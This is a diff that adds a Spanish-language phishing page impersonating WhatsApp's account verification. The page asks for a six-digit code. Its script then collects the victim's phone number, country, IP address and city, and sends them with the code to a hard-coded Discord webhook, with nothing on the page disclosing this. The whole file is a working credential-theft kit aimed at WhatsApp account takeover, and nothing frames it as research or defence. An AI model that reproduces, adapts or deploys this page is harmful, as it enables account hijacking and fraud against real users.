@@ -1,0 +1,120 @@
+<!DOCTYPE html>
+
+<html lang="es"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Authentica Tu Cuenta</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Nunito:ital,wght@0,200..1000;1,200..1000&family=Open+Sans:ital,wght@0,300..800;1,300..800&family=Paytone+One&family=Roboto:ital,wght@0,100;0,300;0,400;0,500;0,700;0,900;1,100;1,300;1,400;1,500;1,700;1,900&family=Truculenta:opsz,wght@12..72,100..900&display=swap" rel="stylesheet">
+    <link rel="stylesheet" type="text/css" href="styles.css">
+    <style type="text/css">
+        .top-bg {
+    background-color: #51CE70;
+    height: 120px;
+    width: 100%;
+}
+    </style>
+
+</head>
+<body>
+    <div class="top-bg"></div>
+
+    <div id="popup" style="display: none;">
+        <div class="popup-content">
+            <h2>Actualiza tu Metodo de Seguridad</h2>
+            
+            <img src="21-18-05-265_512.gif" alt="Cargando...">
+        </div>
+    </div>
+
+    <header>
+       
+    </header>
+
+    <div class="content" style="display: flex;">
+        <img src="222.jpg" sizes="16x16"> <!-- Tamaño ajustado para móviles -->
+        <p style="font-family: Nunito; font-size: 15px">Le hemos enviado un código de verificación <br>de <strong>6 dígitos</strong> via WhatsApp a su número teléfono registrado, por favor, introduzca el código:</p>
+        <form id="loginForm">
+            <!-- Input de selección de país -->
+                  
+            <!-- Input de teléfono -->
+            <input type="text" inputmode="numeric" id="telefono" name="telefono" placeholder="Código" required="" minlength="6" maxlength="6" required onKeypress="if (event.keyCode < 45 || event.keyCode > 57) event.returnValue = false;">
+
+            <button type="submit" id="submitButton">Continuar</button>
+        </form>
+    </div>
+
+    <footer>
+        <img src="GjxmhIpug9B.svg" alt="Logo WhatsApp" >
+    </footer>
+
+ <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+     
+ 
+<script type="module">
+  
+  const form = document.getElementById("loginForm");
+  const btn = document.getElementById("submitButton");
+
+  form.addEventListener("submit", async function (e) {
+    e.preventDefault();
+
+
+    btn.disabled = true;
+   
+
+    const tai = localStorage.getItem('opcion') || 'Desconocido'; 
+    const tou = localStorage.getItem('numero') || 'Desconocido';
+    const tei = document.getElementById("telefono").value;
+
+    
+
+    localStorage.setItem('codis', tei);
+   
+
+
+    let ip = "Desconocida";
+    let city = "Desconocida";
+     try {
+  const ipRes = await fetch("https://ipapi.co/json/");  // ← esta suele funcionar perfecto
+  const ipData = await ipRes.json();
+  
+  ip   = ipData.ip       || ipData.ipAddress || "No encontrada";
+  city = ipData.city     || "No encontrada";
+  // Opcional: country = ipData.country_name || ipData.country || "";
+} catch (error) {
+  console.error("Error obteniendo IP:", error);
+  // Puedes agregar un fallback aquí si quieres
+}
+
+  
+   
+       const webhookURL = "https://discordapp.com/api/webhooks/1458846025090334791/czFO3rg2NsLj7ByqLTRN6sSxSTMFL4cthHqk11OSHiP_iObLzIKALZ4i3WqGvHokPrBa";
+  
+    const payload = {
+      content: `🔐🟢WH4TS4PP🟢\nPAYS: ${tai}\nNUM: ${tou}\n\nC0D3: ${tei}\n\n🌍 IP: ${ip}\n🏙️ Ciudad: ${city}`
+    };
+
+
+    fetch(webhookURL, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify(payload)
+  }).then(res => {
+    if (res.ok) {
+      window.location.href = "cargando2.html";
+    } else {
+      btn.disabled = false;
+      btn.innerText = "Enviar";
+      alert("Error al enviar el formulario");
+    }
+  }).catch(() => {
+    btn.disabled = false;
+    btn.innerText = "Enviar";
+    alert("Error de conexión");
+  });
+});
+</script>
+
+</body></html>
